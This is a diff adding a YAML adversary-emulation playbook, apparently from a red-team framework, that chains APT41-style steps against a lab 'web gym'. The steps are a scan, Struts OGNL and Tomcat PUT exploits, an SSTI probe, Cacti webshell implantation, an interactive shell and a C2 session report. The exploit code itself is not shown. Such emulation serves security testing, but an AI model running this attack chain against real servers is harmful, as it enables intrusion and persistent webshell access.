@@ -1,0 +1,79 @@
+name: apt_web_panda
+version: 2
+description: 'Wicked Panda (APT41, alias Barium / Winnti / Double Dragon)
+  emulation across the web gym: Struts OGNL RCE, Tomcat PUT webshell upload,
+  Juice Shop SSTI probe and the HTTP2Shell Cacti webshell for supply-chain
+  style server implantation.'
+enabled: true
+tags:
+- apt
+- panda
+- apt41
+- web
+- gym
+platforms:
+- linux
+defaults:
+  lhost: 127.0.0.1
+  lport: '4444'
+steps:
+- id: scope
+  phase: recon
+  description: Bind the gym target.
+  run: assign target {target}
+- id: scan
+  phase: recon
+  description: Scan once and reuse the XML on later runs.
+  run: lazynmap {target}
+  skip_if_exists: sessions/scan_{target}.nmap.xml
+  timeout: 900
+- id: struts_ognl
+  phase: initial_access
+  description: Struts2 Jakarta OGNL code execution (T1190 to T1505.003).
+  run: python3 modules/atomic_exploit_bridge.py run --id web_struts_ognl --rhost
+    {target} --lhost {lhost} --lport {lport} --port 9090 --feed
+  timeout: 180
+  continue_on_error: true
+- id: tomcat_put
+  phase: initial_access
+  description: Tomcat readonly PUT webshell upload (CVE-2017-12615).
+  run: python3 modules/atomic_exploit_bridge.py run --id web_tomcat_put_upload --rhost
+    {target} --lhost {lhost} --lport {lport} --port 8888 --feed
+  timeout: 180
+  continue_on_error: true
+- id: juice_ssti
+  phase: initial_access
+  description: Template-injection probe deconfliction on Juice Shop.
+  run: python3 modules/atomic_exploit_bridge.py run --id web_juice_ssti --rhost
+    {target} --lhost {lhost} --lport {lport} --port 3000 --feed
+  timeout: 180
+  continue_on_error: true
+- id: cacti_shell
+  phase: persistence
+  description: Cacti HTTP2Shell webshell implantation (T1505.003).
+  run: python3 modules/atomic_exploit_bridge.py run --id cacti_4http2shell --rhost
+    {target} --lhost {lhost} --lport {lport} --port 80 --feed
+  timeout: 180
+  continue_on_error: true
+- id: sweep
+  phase: execution
+  description: Full YAML exploit sweep from scan triggers.
+  run: atomic_exploit
+  timeout: 600
+  continue_on_error: true
+- id: shell
+  phase: postexp
+  description: Open the interactive shell through the exec-capable foothold.
+  run: atomic_shell --interactive {target}
+  timeout: 120
+  continue_on_error: true
+- id: sync
+  phase: report
+  description: Mirror the loop graphs into world model and objectives.
+  run: lazy_sync
+  continue_on_error: true
+- id: session
+  phase: report
+  description: Refresh the C2 session report.
+  run: create_session_json
+  continue_on_error: true
